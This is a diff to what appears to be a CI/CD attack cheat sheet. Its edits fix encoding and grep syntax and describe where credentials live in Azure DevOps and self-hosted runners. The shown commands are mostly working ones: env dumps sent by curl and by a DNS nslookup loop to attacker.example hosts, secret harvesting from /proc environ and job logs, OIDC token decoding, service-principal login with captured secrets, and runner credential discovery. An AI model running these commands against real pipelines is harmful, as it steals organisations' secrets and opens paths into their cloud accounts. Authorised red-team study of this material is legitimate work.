@@ -101,7 +101,8 @@ strings /proc/*/environ 2>/dev/null | sort -u | grep -iE 'secret|token|key|pass'
 env | base64 | curl -sS -X POST -d @- https://attacker.example/collect
 
 # DNS exfiltration for restricted networks
-for secret in $(env | grep -i SECRET | base64 | fold -w 60); do
+# DNS labels can't carry base64's + / =, so use lowercase base32 (or hex), max 63 chars per label
+for secret in $(env | grep -i SECRET | base32 | tr -d '=\n' | tr 'A-Z' 'a-z' | fold -w 60); do
     nslookup "${secret}.exfil.attacker.example" 2>/dev/null
 done
 
@@ -249,7 +250,8 @@ steps:
         "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | jq -r '.value')
 
       # Decode and examine the claims (header.payload.signature)
-      echo "$OIDC_TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null | jq '.'
+      # JWT segments are unpadded base64url, which base64 -d rejects
+      python3 -c 'import sys,base64,json; p=sys.argv[1].split(".")[1]; print(json.dumps(json.loads(base64.urlsafe_b64decode(p+"="*(-len(p)%4))),indent=1))' "$OIDC_TOKEN"
 
       # The claims include:
       # sub: repo:org/repo:ref:refs/heads/main
@@ -299,7 +301,7 @@ extract_oidc:
   script:
     - |
       # CI_JOB_JWT / CI_JOB_JWT_V2 were removed in GitLab 17.0; tokens come from id_tokens
-      echo "$CUSTOM_TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null | jq '.'
+      python3 -c 'import sys,base64,json; p=sys.argv[1].split(".")[1]; print(json.dumps(json.loads(base64.urlsafe_b64decode(p+"="*(-len(p)%4))),indent=1))' "$CUSTOM_TOKEN"
 
       # Claims include namespace_path, project_path, ref, ref_protected
       # Misconfigured trust policies may not validate ref_protected or project_path
@@ -337,7 +339,7 @@ curl -sS -H "Authorization: token $GITHUB_TOKEN" \
 done
 
 # Search extracted logs for leaked secrets
-grep -rihE '(password|secret|token|key|credential)[\s]*[=:][\s]*\S+' logs_*/ 2>/dev/null
+grep -rihE '(password|secret|token|key|credential)[[:space:]]*[=:][[:space:]]*[^[:space:]]+' logs_*/ 2>/dev/null
 grep -rihE '(AKIA[A-Z0-9]{16}|ghp_[A-Za-z0-9]{36}|sk-[A-Za-z0-9]{20,})' logs_*/ 2>/dev/null
 grep -rihE 'eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+' logs_*/ 2>/dev/null  # JWT tokens
 
@@ -510,7 +512,10 @@ gcloud auth print-access-token
 Cloud service connections and runner tokens provide direct pivot paths from CI/CD into infrastructure.
 
 ```bash
-# Azure DevOps service connections -- credentials injected as env vars
+# Azure DevOps service connections: ADO doesn't inject ARM_* itself. Terraform tasks and
+# pipeline variables commonly set ARM_CLIENT_ID/ARM_CLIENT_SECRET/ARM_TENANT_ID;
+# AzureCLI@2 with addSpnToEnvironment exposes $servicePrincipalId, $servicePrincipalKey
+# (or $idToken for workload identity) and $tenantId
 echo "ARM_CLIENT_ID: $ARM_CLIENT_ID"
 echo "ARM_CLIENT_SECRET: ${ARM_CLIENT_SECRET:0:8}..."
 az login --service-principal -u "$ARM_CLIENT_ID" -p "$ARM_CLIENT_SECRET" -t "$ARM_TENANT_ID"
@@ -527,10 +532,10 @@ aws sts get-caller-identity
 Runner tokens enable job interception and rogue runner registration:
 
 ```bash
-# GitHub Actions self-hosted runner credentials
-cat /home/runner/.runner 2>/dev/null | jq '.'
-cat /home/runner/.credentials 2>/dev/null
-find / -path "*actions-runner*" -name ".runner" 2>/dev/null
+# GitHub Actions self-hosted runner credentials live in the runner's install directory
+RUNNER_DIR=$(dirname "$(find / -path '*actions-runner*' -name .runner 2>/dev/null | head -1)")
+jq '.' "$RUNNER_DIR/.runner"        # agent name, pool, server URL
+ls -la "$RUNNER_DIR"/.credentials*  # existence proves exposure; don't copy the keys
 
 # GitLab runner token extraction
 grep -E '(token|url)' /etc/gitlab-runner/config.toml 2>/dev/null
